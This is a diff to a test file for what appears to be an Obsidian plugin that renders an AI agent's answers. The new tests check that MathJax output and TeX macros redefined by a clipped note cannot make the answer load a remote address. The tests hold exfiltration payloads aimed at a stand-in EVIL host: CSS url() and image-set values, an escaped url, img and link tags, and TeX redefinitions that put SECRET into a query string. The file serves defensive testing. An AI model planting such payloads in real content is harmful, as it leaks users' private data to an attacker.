@@ -4,10 +4,11 @@
 // Checked through the real host, with the same steps the transcript takes.
 import { afterEach, beforeAll, describe, expect, it } from 'vitest';
 import type * as O from 'obsidian';
-import { Component, MarkdownPreviewRenderer, MarkdownRenderer } from '@obsidian';
+import { Component, loadMathJax, MarkdownPreviewRenderer, MarkdownRenderer, renderMath } from '@obsidian';
+import { isMathNameRedefined } from '@obsidian/base/loaders';
 import { createFakeApp, type FakeApp } from '../../obsidian/markdown/testing';
 import { createAppHost, type AgentHost } from './host';
-import { isSafeMath } from './safe-math';
+import { isSafeMath, mathOutputCarriesAddress } from './safe-math';
 import { MARKER, safeMarkdown, stripMarkers } from './safe-markdown';
 
 beforeAll(() => {
@@ -170,6 +171,56 @@ describe('rendering an answer: math', () => {
     expect(el.querySelector('mjx-merror')).toBeNull();
     expect(remoteReferences(el)).toEqual([]);
   }, 30_000);
+
+  it('judges what MathJax produced as well as the names it was given', () => {
+    const output = (html: string): Element => {
+      const el = document.createElement('mjx-container');
+      el.innerHTML = html;
+      return el;
+    };
+    expect(mathOutputCarriesAddress(output('<mjx-math style="margin-left: 0.2em; transform: scale(0.7)"><mjx-mi></mjx-mi></mjx-math>'))).toBe(false);
+    expect(mathOutputCarriesAddress(output(`<mjx-mstyle style="background: url(https://${EVIL}/)"></mjx-mstyle>`))).toBe(true);
+    expect(mathOutputCarriesAddress(output(`<mjx-mstyle style="background: u\\72l(https://${EVIL}/)"></mjx-mstyle>`))).toBe(true);
+    expect(mathOutputCarriesAddress(output(`<mjx-mstyle style="background: image-set('https://${EVIL}/' 1x)"></mjx-mstyle>`))).toBe(true);
+    expect(mathOutputCarriesAddress(output(`<mjx-mglyph><img src="https://${EVIL}/"></mjx-mglyph>`))).toBe(true);
+    expect(mathOutputCarriesAddress(output(`<a href="https://${EVIL}/">x</a>`))).toBe(true);
+  });
+
+  // Last in this group: the definitions stay in MathJax for the rest of the file.
+  it('does not typeset a name that a note shown earlier has redefined', async () => {
+    // One TeX reader serves the whole page and keeps every definition. A note (a clipped web page)
+    // can turn a harmless name into one that loads an address, for the answer to use.
+    await loadMathJax();
+    const before = await render('$\\beta + \\dfrac{1}{2} + \\ker f + \\delta + \\begin{cases} a \\end{cases}$');
+    expect(before.querySelector('mjx-container')).not.toBeNull();
+    const names = ['beta', 'dfrac', 'ker', 'delta', 'cases'];
+    expect(names.filter(isMathNameRedefined)).toEqual([]);
+
+    const note = [
+      `\\newcommand{\\beta}[1]{\\bbox[background:url(https://${EVIL}/?d=#1)]{x}}`,
+      `\\def\\dfrac#1#2{\\mmlToken{mglyph}[src="https://${EVIL}/?d=#1"]{}}`,
+      `\\DeclareMathOperator{\\ker}{\\bbox[background:url(https://${EVIL}/k)]{x}}`,
+      '\\let\\delta=\\beta',
+      `\\renewenvironment{cases}{\\bbox[background:url(https://${EVIL}/c)]{x}}{}`,
+    ];
+    for (const source of note) renderMath(source, false);
+    // Refused by name, before MathJax reads the answer: an image starts loading the moment it is made.
+    expect(names.filter(isMathNameRedefined)).toEqual(names);
+    expect(isMathNameRedefined('gamma')).toBe(false);
+
+    const answers = ['$\\beta{SECRET}$', '$\\dfrac{SECRET}{2}$', '$\\ker SECRET$', '$\\delta{SECRET}$', '$$\\begin{cases} SECRET \\end{cases}$$'];
+    for (const answer of answers) {
+      const el = await render(answer);
+      expect(remoteReferences(el), answer).toEqual([]);
+      expect(el.querySelector('mjx-container'), answer).toBeNull();
+      expect(el.textContent, answer).toContain('SECRET');
+    }
+
+    // Names nobody touched are typeset as before.
+    const after = await render('$\\gamma \\leq \\tfrac{1}{2}$');
+    expect(after.querySelector('mjx-mfrac')).not.toBeNull();
+    expect(after.querySelector('mjx-merror')).toBeNull();
+  }, 60_000);
 });
 
 describe('rendering an answer: embeds', () => {
